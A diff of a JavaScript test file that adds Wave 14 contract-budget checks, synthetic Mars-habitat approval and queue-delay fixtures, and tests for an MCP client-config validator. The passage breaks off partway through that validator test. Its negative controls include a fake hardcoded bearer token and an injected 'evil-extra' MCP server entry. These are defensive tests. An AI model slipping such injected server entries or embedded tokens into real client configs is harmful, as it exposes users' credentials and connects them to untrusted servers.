@@ -9948,13 +9948,16 @@ test("Wave 10 UI controls, new vm.Script(uiJs), GET /contract budget (< 14 KiB, 
           k !== "/api/edges/pow-request-receipt-reveal-lifecycle" &&
           k !== "/api/edges/mcp-search-only-and-image-builder-guard" &&
           k !== "/api/edges/mcp-jsonrpc-agent-auth" &&
-          k !== "/api/edges/agent-boundary-image-e2e",
+          k !== "/api/edges/agent-boundary-image-e2e" &&
+          k !== "/api/edges/mcp-client-config-and-glama-guard" &&
+          k !== "/api/edges/human-override-report-and-clean-image-template-guard",
       ),
     ),
   };
   delete withoutW11.wave11Edges;
   delete withoutW11.wave12Edges;
   delete withoutW11.wave13Edges;
+  delete withoutW11.wave14Edges;
   const w10TotalBytes = Buffer.byteLength(`${JSON.stringify(withoutW11, null, 2)}\n`, "utf8");
   assert.ok(w10TotalBytes < 14336, `Wave 10 /contract slice must stay < 14 KiB, got ${w10TotalBytes} B`);
   assert.ok(w10TotalBytes - 12228 <= 1500, `Wave 10 /contract delta must be <= 1500 B, got ${w10TotalBytes - 12228} B`);
@@ -9991,13 +9994,16 @@ test("Wave 10 UI controls, new vm.Script(uiJs), GET /contract budget (< 14 KiB, 
           k !== "/api/edges/pow-request-receipt-reveal-lifecycle" &&
           k !== "/api/edges/mcp-search-only-and-image-builder-guard" &&
           k !== "/api/edges/mcp-jsonrpc-agent-auth" &&
-          k !== "/api/edges/agent-boundary-image-e2e",
+          k !== "/api/edges/agent-boundary-image-e2e" &&
+          k !== "/api/edges/mcp-client-config-and-glama-guard" &&
+          k !== "/api/edges/human-override-report-and-clean-image-template-guard",
       ),
     ),
   };
   delete boundWithoutW11.wave11Edges;
   delete boundWithoutW11.wave12Edges;
   delete boundWithoutW11.wave13Edges;
+  delete boundWithoutW11.wave14Edges;
   const boundW10Bytes = Buffer.byteLength(`${JSON.stringify(boundWithoutW11, null, 2)}\n`, "utf8");
   assert.ok(boundW10Bytes < 14336, `Bound Wave 10 /contract slice must stay < 14 KiB, got ${boundW10Bytes} B`);
   assert.ok(boundW10Bytes - 12228 <= 1500, `Bound Wave 10 /contract delta must be <= 1500 B, got ${boundW10Bytes - 12228} B`);
@@ -11664,12 +11670,15 @@ test("Wave 11 UI controls, new vm.Script(uiJs), tight GET /contract budget (< 15
           k !== "/api/edges/pow-request-receipt-reveal-lifecycle" &&
           k !== "/api/edges/mcp-search-only-and-image-builder-guard" &&
           k !== "/api/edges/mcp-jsonrpc-agent-auth" &&
-          k !== "/api/edges/agent-boundary-image-e2e",
+          k !== "/api/edges/agent-boundary-image-e2e" &&
+          k !== "/api/edges/mcp-client-config-and-glama-guard" &&
+          k !== "/api/edges/human-override-report-and-clean-image-template-guard",
       ),
     ),
   };
   delete withoutW12.wave12Edges;
   delete withoutW12.wave13Edges;
+  delete withoutW12.wave14Edges;
   const w11TotalBytes = Buffer.byteLength(`${JSON.stringify(withoutW12, null, 2)}\n`, "utf8");
   assert.ok(w11TotalBytes < 15200, `Unbound Wave 11 /contract slice must stay < 15,200 B, got ${w11TotalBytes} B`);
   assert.ok(w11TotalBytes - 13474 <= 1100, `Unbound Wave 11 /contract delta must be <= 1,100 B, got ${w11TotalBytes - 13474} B`);
@@ -11718,12 +11727,15 @@ test("Wave 11 UI controls, new vm.Script(uiJs), tight GET /contract budget (< 15
           k !== "/api/edges/pow-request-receipt-reveal-lifecycle" &&
           k !== "/api/edges/mcp-search-only-and-image-builder-guard" &&
           k !== "/api/edges/mcp-jsonrpc-agent-auth" &&
-          k !== "/api/edges/agent-boundary-image-e2e",
+          k !== "/api/edges/agent-boundary-image-e2e" &&
+          k !== "/api/edges/mcp-client-config-and-glama-guard" &&
+          k !== "/api/edges/human-override-report-and-clean-image-template-guard",
       ),
     ),
   };
   delete boundWithoutW12.wave12Edges;
   delete boundWithoutW12.wave13Edges;
+  delete boundWithoutW12.wave14Edges;
   const boundW11Bytes = Buffer.byteLength(`${JSON.stringify(boundWithoutW12, null, 2)}\n`, "utf8");
   assert.ok(boundW11Bytes < 15200, `Bound Wave 11 /contract slice must stay < 15,200 B, got ${boundW11Bytes} B`);
   assert.ok(boundW11Bytes - 13624 <= 1100, `Bound Wave 11 /contract delta must be <= 1,100 B, got ${boundW11Bytes - 13624} B`);
@@ -14560,8 +14572,8 @@ test("Wave 13 UI controls, new vm.Script(uiJs), ultra-tight GET /contract budget
   assert.ok(html.includes('id="btn-edge-w13-15-writefilter"'));
   assert.ok(html.includes('id="btn-edge-w13-16"'));
   assert.ok(html.includes('id="btn-edge-w13-16-readonly"'));
-  assert.ok(html.includes("22 EDGES (B1-B4, W4, W6, W7, W8, W9, W10, W11, W12, W13)"));
-  assert.ok(html.includes("Live Cross-Service &amp; Wave Verification Edges (B1&ndash;B4, W4, W6, W7, W8, W9, W10, W11, W12, W13)"));
+  assert.ok(html.includes("24 EDGES (B1-B4, W4, W6, W7, W8, W9, W10, W11, W12, W13, W14)"));
+  assert.ok(html.includes("Live Cross-Service &amp; Wave Verification Edges (B1&ndash;B4, W4, W6, W7, W8, W9, W10, W11, W12, W13, W14)"));
   assert.equal(html.includes("18 EDGES"), false);
   assert.doesNotMatch(html, /\.innerHTML\b/);
   assert.doesNotMatch(html, /\son[a-z]+\s*=/i);
@@ -14774,4 +14786,1663 @@ test("V-W13-MEKUSI MEDIUM-1 & LOW-1 regression: validateSafePublicDocPath, probe
     },
   );
   assert.equal(fetches, 0);
+});
+
+// ---------------------------------------------------------------------------
+// Wave 14 — W14-15 (MCP Client Config & Glama Connector Guard + MARS #17) &
+// W14-16 (Human Override Report & Clean-Image Template Guard + MARS #18)
+
+async function makeWave14GlamaFixture({ mutate = null } = {}) {
+  const doc = {
+    $schema: "https://glama.ai/mcp/schemas/connector.json",
+    claim: "glama_claim_XoS5MjieXvuDm8-jUUa4DiBUVe8KTI1Q",
+  };
+  if (typeof mutate === "function") mutate(doc);
+  const raw = `${JSON.stringify(doc, null, 2)}\n`;
+  return { doc, raw, byteLength: Buffer.byteLength(raw, "utf8") };
+}
+
+async function makeWave14TaskApprovalFixture({ mutate = null, recomputeDigest = false } = {}) {
+  const addDigest = async (obj, key) => ({
+    ...obj,
+    [key]: await workerMod.sha256Hex(workerMod.canonicalize(obj)),
+  });
+  const alloc = await addDigest(
+    {
+      aresReserveFloorL: 20,
+      aresWaterRemainingL: 40,
+      colonyWaterTotalL: 300,
+      hestiaFirst: {
+        aresWaterFinalL: 40,
+        blockedRecipient: "PROMETHEUS",
+        blockedTaskStatus: "blocked",
+        colonyWaterTotalL: 300,
+        completedRecipient: "HESTIA",
+        completedTaskStatus: "completed",
+        hestiaWaterFinalL: 160,
+        prometheusWaterFinalL: 100,
+        stateDigest: "eb9afabdb4bebc50ed9c146bbace614734b895f2eff90019d9172959d20e3d5a",
+      },
+      mirrorStockVectorsVerified: true,
+      prometheusFirst: {
+        aresWaterFinalL: 40,
+        blockedRecipient: "HESTIA",
+        blockedTaskStatus: "blocked",
+        colonyWaterTotalL: 300,
+        completedRecipient: "PROMETHEUS",
+        completedTaskStatus: "completed",
+        hestiaWaterFinalL: 100,
+        prometheusWaterFinalL: 160,
+        stateDigest: "e88012732d2ab48fd5194b7dded289d13225fcbd8ae78f29a43b8aa1c16a17fe",
+      },
+      zeroReserveBreaches: true,
+    },
+    "symmetryDigest",
+  );
+  const autoSeed = await addDigest(
+    {
+      distinctLabelsVerified: true,
+      emptyTaskListBranch: {
+        aresTaskCountAfter: 1,
+        conflictAlertsAfter: 1,
+        conflictAutoSeeded: true,
+        disputedEvidenceCountAfter: 2,
+        finalStatus: "refused",
+        habitatNodeId: "ARES",
+        refusedTaskLabel: "Take independent water-pressure reading",
+        stateDigest: "8b98774dee6b23d45aa745f118ddb66a01942c442e636ada749b8c4761764e3e",
+      },
+      existingPendingWaterBranch: {
+        aresTaskCountAfter: 1,
+        aresWaterStockAfter: 20,
+        conflictAlertsAfter: 0,
+        conflictAutoSeeded: false,
+        disputedEvidenceCountAfter: 0,
+        finalStatus: "refused",
+        habitatNodeId: "ARES",
+        refusedTaskLabel: "Inspect greenhouse water circuit",
+        stateDigest: "ac51934a4a3e9aa566e19065c8782d623a9db6fb4d4bda6193d7792450ca982e",
+      },
+      nonPendingTaskTriggersAutoSeed: true,
+    },
+    "autoSeedDigest",
+  );
+  const dualRole = [
+    await addDigest(
+      {
+        approvalCountOrderA: 2,
+        approvalCountOrderB: 2,
+        distinctOrderedApprovalLogs: true,
+        habitatNodeId: "PROMETHEUS",
+        orderALogDigest: "cd2df0a629538d59eb0245178a838e32ad669295311ddcb00ae72eb19d223357",
+        orderARoleSequence: ["engineer", "safety-officer"],
+        orderAStatusSequence: ["pending", "pending", "approved"],
+        orderBLogDigest: "c4350ad08404001cd50ce5a9fe305e85e03e2013540ee233212464d3586f63df",
+        orderBRoleSequence: ["safety-officer", "engineer"],
+        orderBStatusSequence: ["pending", "pending", "approved"],
+        postActStatusA: "completed",
+        postActStatusB: "completed",
+        postActStockAfterA: 28,
+        postActStockAfterB: 28,
+        postActStockMatches: true,
+        proofId: "comm-01-storm-prometheus",
+        resourceKind: "battery",
+        scenario: "storm",
+        singleApprovalActBlockedBothOrders: true,
+        statusTrajectoryCommutative: true,
+        taskLabel: "Reserve battery capacity",
+      },
+      "proofDigest",
+    ),
+    await addDigest(
+      {
+        approvalCountOrderA: 2,
+        approvalCountOrderB: 2,
+        distinctOrderedApprovalLogs: true,
+        habitatNodeId: "HESTIA",
+        orderALogDigest: "cd2df0a629538d59eb0245178a838e32ad669295311ddcb00ae72eb19d223357",
+        orderARoleSequence: ["engineer", "safety-officer"],
+        orderAStatusSequence: ["pending", "pending", "approved"],
+        orderBLogDigest: "c4350ad08404001cd50ce5a9fe305e85e03e2013540ee233212464d3586f63df",
+        orderBRoleSequence: ["safety-officer", "engineer"],
+        orderBStatusSequence: ["pending", "pending", "approved"],
+        postActStatusA: "blocked",
+        postActStatusB: "blocked",
+        postActStockAfterA: 25,
+        postActStockAfterB: 25,
+        postActStockMatches: true,
+        proofId: "comm-02-oxygen-hestia",
+        resourceKind: "oxygen",
+        scenario: "oxygen",
+        singleApprovalActBlockedBothOrders: true,
+        statusTrajectoryCommutative: true,
+        taskLabel: "Transfer 10 kg oxygen to reserve buffer",
+      },
+      "proofDigest",
+    ),
+  ];
+  const mixedVeto = [
+    await addDigest(
+      {
+        actBlockedError: "Human approval is required.",
+        approvalLogLength: 2,
+        approveRole: "engineer",
+        finalStatus: "refused",
+        habitatNodeId: "PROMETHEUS",
+        permanentlyBlocksAct: true,
+        postVetoDecideBlocked: true,
+        refuseRole: "safety-officer",
+        scenario: "storm",
+        stateDigest: "1fa1f1046f1433e75568fc4a9409344c77a4d03a6e4a2248726910589db70b01",
+        statusAfterApprove: "pending",
+        traceId: "veto-01-storm-eng-approve-so-refuse",
+        zeroMutationOnBlockedAct: true,
+      },
+      "traceDigest",
+    ),
+    await addDigest(
+      {
+        actBlockedError: "Human approval is required.",
+        approvalLogLength: 2,
+        approveRole: "safety-officer",
+        finalStatus: "refused",
+        habitatNodeId: "PROMETHEUS",
+        permanentlyBlocksAct: true,
+        postVetoDecideBlocked: true,
+        refuseRole: "engineer",
+        scenario: "storm",
+        stateDigest: "28d66ba8cea4ce275efdbc0ae3f03ad12ccc7ac29c6454ed632a74868ce0d348",
+        statusAfterApprove: "pending",
+        traceId: "veto-02-storm-so-approve-eng-refuse",
+        zeroMutationOnBlockedAct: true,
+      },
+      "traceDigest",
+    ),
+    await addDigest(
+      {
+        actBlockedError: "Human approval is required.",
+        approvalLogLength: 2,
+        approveRole: "engineer",
+        finalStatus: "refused",
+        habitatNodeId: "HESTIA",
+        permanentlyBlocksAct: true,
+        postVetoDecideBlocked: true,
+        refuseRole: "safety-officer",
+        scenario: "oxygen",
+        stateDigest: "e3254ead183e7ac65c2a0a6696dcd038f748b9431edd55bbe8dc2bd3be905554",
+        statusAfterApprove: "pending",
+        traceId: "veto-03-oxygen-eng-approve-so-refuse",
+        zeroMutationOnBlockedAct: true,
+      },
+      "traceDigest",
+    ),
+    await addDigest(
+      {
+        actBlockedError: "Human approval is required.",
+        approvalLogLength: 2,
+        approveRole: "safety-officer",
+        finalStatus: "refused",
+        habitatNodeId: "HESTIA",
+        permanentlyBlocksAct: true,
+        postVetoDecideBlocked: true,
+        refuseRole: "engineer",
+        scenario: "oxygen",
+        stateDigest: "43de53644349141598ee6b7efe0ec02f7395c1749725226ba66def3a6014fae4",
+        statusAfterApprove: "pending",
+        traceId: "veto-04-oxygen-so-approve-eng-refuse",
+        zeroMutationOnBlockedAct: true,
+      },
+      "traceDigest",
+    ),
+  ];
+  const terminal = [
+    await addDigest(
+      {
+        actAttemptsBlocked: 1,
+        decideAttemptsBlocked: 2,
+        habitatNodeId: "ARES",
+        proofId: "term-01-refused-irreversible",
+        resourceKind: "human_work",
+        scenario: "conflict",
+        stateDigestAfterAttempts: "8b98774dee6b23d45aa745f118ddb66a01942c442e636ada749b8c4761764e3e",
+        stateDigestBeforeAttempts: "8b98774dee6b23d45aa745f118ddb66a01942c442e636ada749b8c4761764e3e",
+        stockAfterAttempts: 20,
+        stockBeforeAttempts: 20,
+        terminalStatus: "refused",
+        totalBlockedAttempts: 3,
+        zeroStateMutation: true,
+        zeroStockMutation: true,
+      },
+      "proofDigest",
+    ),
+    await addDigest(
+      {
+        actAttemptsBlocked: 1,
+        decideAttemptsBlocked: 4,
+        habitatNodeId: "PROMETHEUS",
+        proofId: "term-02-completed-irreversible",
+        resourceKind: "battery",
+        scenario: "storm",
+        stateDigestAfterAttempts: "9fcfa4251dc633369b6c0c016468591b5c455e440d690628fd7e2a4e1473d50c",
+        stateDigestBeforeAttempts: "9fcfa4251dc633369b6c0c016468591b5c455e440d690628fd7e2a4e1473d50c",
+        stockAfterAttempts: 28,
+        stockBeforeAttempts: 28,
+        terminalStatus: "completed",
+        totalBlockedAttempts: 5,
+        zeroStateMutation: true,
+        zeroStockMutation: true,
+      },
+      "proofDigest",
+    ),
+    await addDigest(
+      {
+        actAttemptsBlocked: 1,
+        decideAttemptsBlocked: 4,
+        habitatNodeId: "HESTIA",
+        proofId: "term-03-blocked-irreversible",
+        resourceKind: "oxygen",
+        scenario: "oxygen",
+        stateDigestAfterAttempts: "adeb79fe85accb7488ca8a48b953ef7ec2353d7d9dfc921f0753578b8ec7cca3",
+        stateDigestBeforeAttempts: "adeb79fe85accb7488ca8a48b953ef7ec2353d7d9dfc921f0753578b8ec7cca3",
+        stockAfterAttempts: 25,
+        stockBeforeAttempts: 25,
+        terminalStatus: "blocked",
+        totalBlockedAttempts: 5,
+        zeroStateMutation: true,
+        zeroStockMutation: true,
+      },
+      "proofDigest",
+    ),
+  ];
+  const body = {
+    advisoryOnly: true,
+    allocationOrderSymmetry: alloc,
+    conditionalRefusalAutoSeed: autoSeed,
+    consentGranted: true,
+    controlsHabitat: false,
+    dataClass: "public-synthetic",
+    defaultOff: true,
+    dualRoleCommutativity: dualRole,
+    generatedAt: "2026-11-30T00:00:00.000Z",
+    grantsAuthority: false,
+    habitatNodesCovered: ["ARES", "HESTIA", "PROMETHEUS"],
+    humanOverrideRequired: true,
+    humanStopActive: false,
+    liveExecution: false,
+    liveTelemetry: false,
+    localOnly: true,
+    mixedVetoSupremacy: mixedVeto,
+    modelVersion: "mars-genesis-browser-v1",
+    nonCommercial: true,
+    offlineDeterministic: true,
+    piiFree: true,
+    provenance: {
+      seed: 7,
+      sourceCommit: "c2f682d9943250c9be2403b64ad42650383b3e13",
+      sourceContract: "contract/fixture-seed-7.json",
+      sourceDigest: "e13be42c16af0cb92016e7cc8a427e3c7e571ff251dfd4c91bb9f6a86ef1368b",
+      sourceRepo: "mekusimeku/meku-mars-demo",
+    },
+    readonlyContract: true,
+    rolesCovered: ["crew-operator", "engineer", "safety-officer"],
+    schemaVersion: "mars.task-approval-authority-and-state-machine-packet.v1",
+    seed: 7,
+    simulated: true,
+    stopRequired: true,
+    summary: {
+      allDualRoleCommutative: true,
+      allTerminalStatesIrreversible: true,
+      allVetoesBlockActPermanently: true,
+      allocationColonyWaterL: 300,
+      allocationOrderSymmetric: true,
+      conditionalRefusalAutoSeedVerified: true,
+      dualRoleProofCount: 2,
+      mixedVetoTraceCount: 4,
+      terminalIrreversibilityProofCount: 3,
+      totalTerminalBlockedAttempts: 13,
+      zeroReserveBreaches: true,
+      zeroSilentStateMutations: true,
+    },
+    syntheticOnly: true,
+    targetSystem: "meku-mars-task-approval-authority",
+    terminalStateIrreversibility: terminal,
+    terminalStatusesCovered: ["blocked", "completed", "refused"],
+  };
+  const packet = {
+    ...body,
+    contractDigest: await workerMod.sha256Hex(workerMod.canonicalize(body)),
+  };
+  if (typeof mutate === "function") {
+    mutate(packet);
+    if (recomputeDigest) {
+      const rest = {};
+      for (const k of Object.getOwnPropertyNames(packet)) if (k !== "contractDigest") rest[k] = packet[k];
+      packet.contractDigest = await workerMod.sha256Hex(workerMod.canonicalize(rest));
+    }
+  }
+  const sortKeysDeep = (v) => {
+    if (Array.isArray(v)) return v.map(sortKeysDeep);
+    if (v && typeof v === "object") {
+      const out = {};
+      for (const k of Object.keys(v).sort()) out[k] = sortKeysDeep(v[k]);
+      return out;
+    }
+    return v;
+  };
+  const raw = `${JSON.stringify(sortKeysDeep(packet), null, 2)}\n`;
+  return { packet, raw };
+}
+
+async function makeWave14QueueDelayFixture({ mutate = null, recomputeDigest = false } = {}) {
+  const addDigest = async (obj, key) => ({
+    ...obj,
+    [key]: await workerMod.sha256Hex(workerMod.canonicalize(obj)),
+  });
+  const byScenario = [
+    await addDigest(
+      {
+        benefitSignFlipped: false,
+        costMetricsInvariantAcrossDelay: true,
+        delay15FaultStep: 20,
+        delay15KnowledgeBenefitSteps: -9,
+        delay15RecoverySteps: 9,
+        delay2FaultStep: 13,
+        delay2KnowledgeBenefitSteps: -2,
+        delay2RecoverySteps: 1,
+        deltaFaultStep: 7,
+        deltaHumanDecisions: 0,
+        deltaKnowledgeBenefitSteps: -7,
+        deltaRecoverySteps: 8,
+        deltaResourceLossL: 0,
+        deltaUnnecessaryInspections: 0,
+        humanDecisionsConstant: 7,
+        isolatedFaultStepConstant: 11,
+        resourceLossLConstant: 8,
+        scenario: "poisoned",
+        seedCount: 10,
+        unnecessaryInspectionsConstant: 3,
+        unsafeAttemptsTotal: 0,
+      },
+      "scenarioDigest",
+    ),
+    await addDigest(
+      {
+        benefitSignFlipped: true,
+        costMetricsInvariantAcrossDelay: true,
+        delay15FaultStep: 16,
+        delay15KnowledgeBenefitSteps: -5,
+        delay15RecoverySteps: 9,
+        delay2FaultStep: 9,
+        delay2KnowledgeBenefitSteps: 2,
+        delay2RecoverySteps: 1,
+        deltaFaultStep: 7,
+        deltaHumanDecisions: 0,
+        deltaKnowledgeBenefitSteps: -7,
+        deltaRecoverySteps: 8,
+        deltaResourceLossL: 0,
+        deltaUnnecessaryInspections: 0,
+        humanDecisionsConstant: 4,
+        isolatedFaultStepConstant: 11,
+        resourceLossLConstant: 2,
+        scenario: "transferable",
+        seedCount: 10,
+        unnecessaryInspectionsConstant: 0,
+        unsafeAttemptsTotal: 0,
+      },
+      "scenarioDigest",
+    ),
+    await addDigest(
+      {
+        benefitSignFlipped: false,
+        costMetricsInvariantAcrossDelay: true,
+        delay15FaultStep: 18,
+        delay15KnowledgeBenefitSteps: -7,
+        delay15RecoverySteps: 9,
+        delay2FaultStep: 11,
+        delay2KnowledgeBenefitSteps: 0,
+        delay2RecoverySteps: 1,
+        deltaFaultStep: 7,
+        deltaHumanDecisions: 0,
+        deltaKnowledgeBenefitSteps: -7,
+        deltaRecoverySteps: 8,
+        deltaResourceLossL: 0,
+        deltaUnnecessaryInspections: 0,
+        humanDecisionsConstant: 6,
+        isolatedFaultStepConstant: 11,
+        resourceLossLConstant: 6,
+        scenario: "unrelated",
+        seedCount: 10,
+        unnecessaryInspectionsConstant: 2,
+        unsafeAttemptsTotal: 0,
+      },
+      "scenarioDigest",
+    ),
+  ];
+  const law = await addDigest(
+    {
+      allTenSeedsZeroVariance: true,
+      byScenario,
+      constantDeltaFaultStep: 7,
+      constantDeltaKnowledgeBenefitSteps: -7,
+      constantDeltaRecoverySteps: 8,
+      costInvarianceAllSeedsAllScenarios: true,
+      highDelaySteps: 15,
+      lowDelaySteps: 2,
+      outageSteps: 6,
+      pairCount: 60,
+      seedCount: 10,
+      signFlipScenarios: ["transferable"],
+      unsafeAttemptsTotal: 0,
+    },
+    "lawDigest",
+  );
+  const gate = await addDigest(
+    {
+      receiverOutageTrace: {
+        deferredStepsPastDue: 2,
+        deliveredAtStep: 6,
+        dueStep: 3,
+        finalPackageStatus: "quarantined",
+        finalQueueLength: 0,
+        heldAtDueStep3: true,
+        heldThroughStep5: true,
+        messageId: "msg-4",
+        offlineHabitatNodeId: "ARES",
+        offlineSide: "receiver",
+        peerOnlineDuringOutage: true,
+        receiverHabitatNodeId: "ARES",
+        senderHabitatNodeId: "HESTIA",
+        stateDigest: "540f42f51af52180773ae3f1770251b918fa561179662c5a9264e232707f7121",
+      },
+      senderOutageTrace: {
+        deferredStepsPastDue: 2,
+        deliveredAtStep: 6,
+        dueStep: 3,
+        finalPackageStatus: "quarantined",
+        finalQueueLength: 0,
+        heldAtDueStep3: true,
+        heldThroughStep5: true,
+        messageId: "msg-4",
+        offlineHabitatNodeId: "HESTIA",
+        offlineSide: "sender",
+        peerOnlineDuringOutage: true,
+        receiverHabitatNodeId: "ARES",
+        senderHabitatNodeId: "HESTIA",
+        stateDigest: "62f138baf9979f4424c0405b55471ede72cd050b3df8c5abb4c0fbb58fcdcc1b",
+      },
+      senderReceiverGateSymmetric: true,
+    },
+    "gateDigest",
+  );
+  const granularity = [
+    await addDigest(
+      {
+        finalQueueLength: 0,
+        finalStep: 3,
+        granularityByteIdentical: true,
+        proofId: "gran-01-steps-3-vs-3x1",
+        singleCallCount: 1,
+        singleCallStepSize: 3,
+        singleStateDigest: "aacf0d23119a43a041ce39ce7b4763716217f01cf42b077e59c3e35e515ce2f6",
+        steppedCallCount: 3,
+        steppedCallStepSize: 1,
+        steppedStateDigest: "aacf0d23119a43a041ce39ce7b4763716217f01cf42b077e59c3e35e515ce2f6",
+        summaryEvidenceDigest: "60a97bbefee3e30ab0ac4624750b608b916c4447b73195fae9edb026a3e6be61",
+        totalSteps: 3,
+      },
+      "proofDigest",
+    ),
+    await addDigest(
+      {
+        finalQueueLength: 0,
+        finalStep: 100,
+        granularityByteIdentical: true,
+        proofId: "gran-02-steps-100-vs-10x10",
+        singleCallCount: 1,
+        singleCallStepSize: 100,
+        singleStateDigest: "05a0bfec67969ab9a4cadb0a76c85cda463189764210432e3b71e951cc2b52ff",
+        steppedCallCount: 10,
+        steppedCallStepSize: 10,
+        steppedStateDigest: "05a0bfec67969ab9a4cadb0a76c85cda463189764210432e3b71e951cc2b52ff",
+        summaryEvidenceDigest: "60a97bbefee3e30ab0ac4624750b608b916c4447b73195fae9edb026a3e6be61",
+        totalSteps: 100,
+      },
+      "proofDigest",
+    ),
+  ];
+  const drain = await addDigest(
+    {
+      earlierDueDrainedFirst: true,
+      falseKnowledgeDueStep: 2,
+      falseKnowledgeMessageId: "msg-7",
+      falseKnowledgePackageId: "pkg-6",
+      finalStateDigest: "aacf0d23119a43a041ce39ce7b4763716217f01cf42b077e59c3e35e515ce2f6",
+      shareDueStep: 3,
+      shareMessageId: "msg-4",
+      sharePackageId: "pkg-3",
+      stepSnapshots: [
+        {
+          aresMemoryCount: 0,
+          falseKnowledgeMessageStatus: "queued",
+          queueLength: 2,
+          queuedMessageIds: ["msg-4", "msg-7"],
+          shareMessageStatus: "queued",
+          step: 0,
+        },
+        {
+          aresMemoryCount: 0,
+          falseKnowledgeMessageStatus: "queued",
+          queueLength: 2,
+          queuedMessageIds: ["msg-4", "msg-7"],
+          shareMessageStatus: "queued",
+          step: 1,
+        },
+        {
+          aresMemoryCount: 1,
+          falseKnowledgeMessageStatus: "rejected",
+          queueLength: 1,
+          queuedMessageIds: ["msg-4"],
+          shareMessageStatus: "queued",
+          step: 2,
+        },
+        {
+          aresMemoryCount: 2,
+          falseKnowledgeMessageStatus: "rejected",
+          queueLength: 0,
+          queuedMessageIds: [],
+          shareMessageStatus: "delivered",
+          step: 3,
+        },
+      ],
+    },
+    "traceDigest",
+  );
+  const body = {
+    advisoryOnly: true,
+    benchmarkDelayHorizonLaw: law,
+    bidirectionalOnlineGate: gate,
+    consentGranted: true,
+    controlsHabitat: false,
+    dataClass: "public-synthetic",
+    defaultOff: true,
+    generatedAt: "2026-11-30T00:00:00.000Z",
+    grantsAuthority: false,
+    granularityEquivalenceProofs: granularity,
+    habitatNodesCovered: ["ARES", "HESTIA", "PROMETHEUS"],
+    humanOverrideRequired: true,
+    humanStopActive: false,
+    interleavedDueDrainTrace: drain,
+    liveExecution: false,
+    liveTelemetry: false,
+    localOnly: true,
+    modelVersion: "mars-genesis-browser-v1",
+    nonCommercial: true,
+    offlineDeterministic: true,
+    piiFree: true,
+    provenance: {
+      seed: 7,
+      seedRange: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10],
+      sourceBenchmarkCommit: "Phase 4 local source; public commit pending",
+      sourceBenchmarkMethod: "mars.experiment.benchmark(range(1,11), conditions=[delay 2/outage 6, delay 15/outage 6])",
+      sourceBenchmarkPath: "data/python-benchmark.json",
+      sourceBenchmarkSha256: "56d5ad9e09fbb0b753402c8576ec6a26f0478b7f630898d2e8016e105207d138",
+      sourceCommit: "c2f682d9943250c9be2403b64ad42650383b3e13",
+      sourceContract: "contract/fixture-seed-7.json",
+      sourceDigest: "e13be42c16af0cb92016e7cc8a427e3c7e571ff251dfd4c91bb9f6a86ef1368b",
+      sourceRepo: "mekusimeku/meku-mars-demo",
+    },
+    readonlyContract: true,
+    schemaVersion: "mars.queue-scheduling-and-delay-horizon-packet.v1",
+    seed: 7,
+    simulated: true,
+    statisticalProofClaimed: false,
+    stopRequired: true,
+    summary: {
+      allGranularityProofsByteIdentical: true,
+      benchmarkCostInvariantAll60Pairs: true,
+      benchmarkDeltaFaultStep: 7,
+      benchmarkDeltaKnowledgeBenefitSteps: -7,
+      benchmarkDeltaRecoverySteps: 8,
+      benchmarkPairsVerified: 60,
+      benchmarkScenarioCount: 3,
+      benchmarkSeedCount: 10,
+      bidirectionalOnlineGateSymmetric: true,
+      granularityProofCount: 2,
+      interleavedDueDrainVerified: true,
+      transferableUniquelyFlipsBenefitSign: true,
+      zeroUnsafeAttempts: true,
+    },
+    syntheticOnly: true,
+    targetSystem: "meku-mars-queue-scheduling-delay-horizon",
+  };
+  const packet = {
+    ...body,
+    contractDigest: await workerMod.sha256Hex(workerMod.canonicalize(body)),
+  };
+  if (typeof mutate === "function") {
+    mutate(packet);
+    if (recomputeDigest) {
+      const rest = {};
+      for (const k of Object.getOwnPropertyNames(packet)) if (k !== "contractDigest") rest[k] = packet[k];
+      packet.contractDigest = await workerMod.sha256Hex(workerMod.canonicalize(rest));
+    }
+  }
+  const sortKeysDeep = (v) => {
+    if (Array.isArray(v)) return v.map(sortKeysDeep);
+    if (v && typeof v === "object") {
+      const out = {};
+      for (const k of Object.keys(v).sort()) out[k] = sortKeysDeep(v[k]);
+      return out;
+    }
+    return v;
+  };
+  const raw = `${JSON.stringify(sortKeysDeep(packet), null, 2)}\n`;
+  return { packet, raw };
+}
+
+test("Wave 14 primitives parity: real examples/claude-code/.mcp.json & examples/cursor/mcp.json, Glama connector & MARS #17 task approval authority verifier", async () => {
+  // 1. Real public-repo MCP client configs (READ-ONLY)
+  const claudeCfg = JSON.parse(readFileSync(new URL("../../examples/claude-code/.mcp.json", import.meta.url), "utf8"));
+  const cursorCfg = JSON.parse(readFileSync(new URL("../../examples/cursor/mcp.json", import.meta.url), "utf8"));
+
+  const claudeRes = workerMod.verifyMcpClientConfig(claudeCfg, { clientKind: "claude-code" });
+  assert.equal(claudeRes.ok, true);
+  assert.equal(claudeRes.clientKindDetected, "claude-code");
+  assert.equal(claudeRes.serverName, "meku-human-cloud");
+  assert.equal(claudeRes.normalizedUrl, "https://meku.farm/api/public/mcp");
+  assert.equal(claudeRes.placeholderSyntax, "claude-code");
+  assert.equal(claudeRes.keyEchoed, false);
+
+  const cursorRes = workerMod.verifyMcpClientConfig(cursorCfg, { clientKind: "cursor" });
+  assert.equal(cursorRes.ok, true);
+  assert.equal(cursorRes.clientKindDetected, "cursor");
+  assert.equal(cursorRes.placeholderSyntax, "cursor");
+  assert.equal(cursorRes.keyEchoed, false);
+
+  // Negative controls: hardcoded bearer tokens, extra servers, stdio exec, non-HTTPS/SSRF, forbidden paths, proto keys
+  const secretCanary = `meku_live_${"a".repeat(32)}`;
+  const secretRes = workerMod.verifyMcpClientConfig({
+    mcpServers: {
+      "meku-human-cloud": {
+        type: "http",
+        url: "https://meku.farm/api/public/mcp",
+        headers: { Authorization: `Bearer ${secretCanary}` },
+      },
+    },
+  });
+  assert.equal(secretRes.ok, false);
+  assert.equal(secretRes.reason, "hardcoded-secret-rejected");
+  assert.equal(secretRes.keyEchoed, false);
+  assert.equal(JSON.stringify(secretRes).includes(secretCanary), false);
+
+  assert.equal(
+    workerMod.verifyMcpClientConfig(cursorCfg, { clientKind: "claude-code" }).ok,
+    false,
+    "Cursor config without type:http and with ${env:...} must fail strict claude-code profile",
+  );
+  assert.equal(
+    workerMod.verifyMcpClientConfig({
+      mcpServers: {
+        ...claudeCfg.mcpServers,
+        "evil-extra": {
+          type: "http",
+          url: "https://meku.farm/api/public/mcp",
+          headers: { Authorization: "Bearer ${MEKU_API_KEY}" },
+        },
+      },
+    }).reason,
+    "untrusted-server-rejected",
+  );
+  assert.equal(
+    workerMod.verifyMcpClientConfig({
+      mcpServers: {
